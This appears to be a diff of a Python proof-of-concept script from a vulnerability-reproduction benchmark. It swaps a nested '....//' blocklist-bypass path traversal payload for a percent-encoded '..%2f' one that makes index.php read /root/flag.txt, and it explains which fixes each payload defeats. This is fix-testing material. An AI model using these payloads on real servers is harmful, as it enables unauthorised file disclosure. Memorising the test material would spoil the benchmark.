@@ -1,28 +1,28 @@
-"""Variant (class: path traversal / local file include, CWE-22) - blocklist bypass.
+"""Variant (class: path traversal / local file include, CWE-22) - URL-encoded traversal.
 
-Same sink and entry point, but the traversal is written with nested ``....//`` segments. A single
-non-recursive ``str_replace('../', '')`` pass (the kind a plausible bad fix adds) rewrites each
-``....//`` into ``../`` and re-creates a working traversal from a string that contained no ``../``.
-It therefore still reaches the flag against that blocklist fix, proving that scrubbing the ``../``
-token is not a fix; only constraining the include target at the root cause is. (On the unfiltered
-upstream the literal ``....`` directories do not exist, so this variant's role is to defeat the
-blocklist control.)
+Same sink and entry point as the PoC, with the ``../`` separators percent-encoded (``..%2f``). The
+PHP server URL-decodes the query value before ``$_GET['page']``, so on the unfiltered upstream the
+decoded ``../../../../..`` climbs out of the web root to the flag (this variant reproduces on the
+vulnerable build). The authored bad fix strips a leading ``../`` run from the already-decoded value,
+so this leading-``../`` payload is blocked by it - a genuine, upstream-reproducing second technique
+that the correct allowlist fix also stops. (variant_1, which does not start with ``../``, is the
+payload that survives the bad fix at F6.)
 
 Contract: as ``poc_target.py``.
 """
 import os
 import sys
 import urllib.error
-import urllib.parse
 import urllib.request
 
 flag = os.environ["ARES_RUN_FLAG"]
 base = sys.argv[1].rstrip("/")
 
-# Each "....//" collapses to "../" after one str_replace('../', '') pass.
-PAYLOAD = "....//....//....//....//....//root/flag.txt"
+# Pre-encoded: the server decodes %2f -> "/", giving ../../../../../root/flag.txt at the sink.
+# Not passed through urllib.parse.quote (that would double-encode the % signs).
+PAYLOAD = "..%2f..%2f..%2f..%2f..%2froot/flag.txt"
 
-url = base + "/index.php?page=" + urllib.parse.quote(PAYLOAD, safe="")
+url = base + "/index.php?page=" + PAYLOAD
 try:
     body = urllib.request.urlopen(url, timeout=25).read().decode("utf-8", "replace")  # noqa: S310
 except urllib.error.HTTPError as exc:
